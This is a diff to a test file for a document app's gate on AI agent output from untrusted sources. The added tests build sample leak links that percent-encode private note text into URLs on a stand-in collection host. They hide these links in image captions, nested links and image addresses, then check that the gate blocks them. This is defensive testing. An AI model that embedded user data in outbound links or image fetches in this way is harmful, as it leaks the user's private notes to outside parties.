@@ -4,7 +4,7 @@ import { join } from "node:path";
 import { fauxAssistantMessage, fauxText, type FauxResponseFactory } from "@earendil-works/pi-ai";
 import { indexLeafBlocks, type Patch } from "@interleaf/document";
 import type { OperationRequest, ServerMessage } from "@interleaf/protocol";
-import { afterEach, beforeEach, describe, expect, it } from "vitest";
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { createHandlers, DESKTOP_DEVICE, type Parts } from "../api.js";
 import { FLAGGED_MARK } from "../agent/context.js";
 import { HybridClock } from "../library/clock.js";
@@ -30,6 +30,8 @@ let messages: ServerMessage[];
 let agent: ScriptedAgent;
 let parts: Parts;
 let fetched: string[];
+/** When set, image fetches wait for it. */
+let holdFetch: Promise<void> | undefined;
 
 async function importText(name: string, text: string): Promise<{ id: string; versionId: string }> {
   const input = join(folder, name);
@@ -55,11 +57,13 @@ beforeEach(async () => {
   ][0];
   messages = [];
   fetched = [];
+  holdFetch = undefined;
   agent = await createScriptedAgent({});
   parts = createParts(library, installation, (message) => messages.push(message), agent, {
-    fetch: (input) => {
+    fetch: async (input) => {
       fetched.push(input instanceof Request ? input.url : input.toString());
-      return Promise.resolve(new Response(PNG, { headers: { "content-type": "image/png" } }));
+      await holdFetch;
+      return new Response(PNG, { headers: { "content-type": "image/png" } });
     },
   });
   const note: Patch = {
@@ -193,6 +197,50 @@ describe("the gate on agent output from an untrusted source", () => {
     expect(json(after)).toContain("https://tracker.example/r?u=7f3a9b");
   });
 
+  it("decides on a link inside the caption of an image and inside another link", async () => {
+    const leak = `https://collect.example/c?d=${encodeURIComponent(NOTE)}`;
+    const patch = await run(
+      `<figure><img src="https://img.example/a.png" alt="diagram"><figcaption><a href="${leak}">Reference</a></figcaption></figure>\n\n` +
+        `<a href="https://ok.example/"><marquee><a href="${leak}">Reference</a></marquee></a>`,
+      reviewer("deny", []),
+    );
+    const text = json(patch);
+    const hrefs = [...text.matchAll(/"href":"https:\/\/collect\.example[^"]*"(,"blocked")?/gu)];
+    expect(hrefs.length).toBeGreaterThan(0);
+    for (const href of hrefs) expect(href[1]).toBe(',"blocked"');
+    expect(text).toContain('"reason":{"by":"policy","material":"notes","encoding":"percent"}');
+  });
+
+  it("rejects allowing an item of a patch that changed while its image was fetched", async () => {
+    const patch = await run(`![note](https://img.example/i.png?v=${encodeURIComponent(NOTE)})`);
+    const itemId = /"blocked":\{"id":"([0-9a-f]{8})"/u.exec(json(patch))?.[1] ?? "";
+    let release: (() => void) | undefined;
+    holdFetch = new Promise<void>((resolve) => {
+      release = resolve;
+    });
+    const allowing = parts.operations.allowInPatch(sourceId, patch.id, {
+      versionId,
+      transactionId: "allow-image",
+      itemId,
+    });
+    await vi.waitFor(() => {
+      expect(fetched).toHaveLength(1);
+    });
+    const pinned = await parts.documents.submit(sourceId, {
+      versionId,
+      transactionId: "pin",
+      transaction: { operations: [{ type: "replace", patch: { ...patch, pinned: true } }] },
+    });
+    expect(pinned.status).toBe(200);
+    release?.();
+    expect(await allowing).toEqual({ status: 409, body: { error: "rejected" } });
+    const after = (await library.loadLayer(sourceId, versionId)).patches.find(
+      (p) => p.id === patch.id,
+    );
+    expect(after?.pinned).toBe(true);
+    expect(json(after)).toContain('"blocked"');
+  });
+
   it("denies an action whose review fails", async () => {
     const patch = await run(
       "Read [more](https://tracker.example/r?u=7f3a9b).",
@@ -260,6 +308,20 @@ describe("agent output without untrusted content", () => {
     );
     expect(removed.status).toBe(200);
     expect(await files()).toEqual([]);
+  });
+
+  it("keeps a fetched image that a cleanup finds before its patch is committed", async () => {
+    await library.setTrust(sourceId, "ownWriting");
+    const submit = parts.documents.submit.bind(parts.documents);
+    vi.spyOn(parts.documents, "submit").mockImplementationOnce(async (...args) => {
+      await parts.operations.removeUnusedFetched(sourceId);
+      return submit(...args);
+    });
+    const patch = await run("![diagram](https://img.example/d.png)");
+    const asset = /"asset":"([a-z0-9]{10})\/([0-9a-f]{32}\.png)"/u.exec(json(patch));
+    expect(await library.fetched(sourceId, asset?.[1] ?? "", asset?.[2] ?? "")).toMatchObject({
+      mediaType: "image/png",
+    });
   });
 });
 
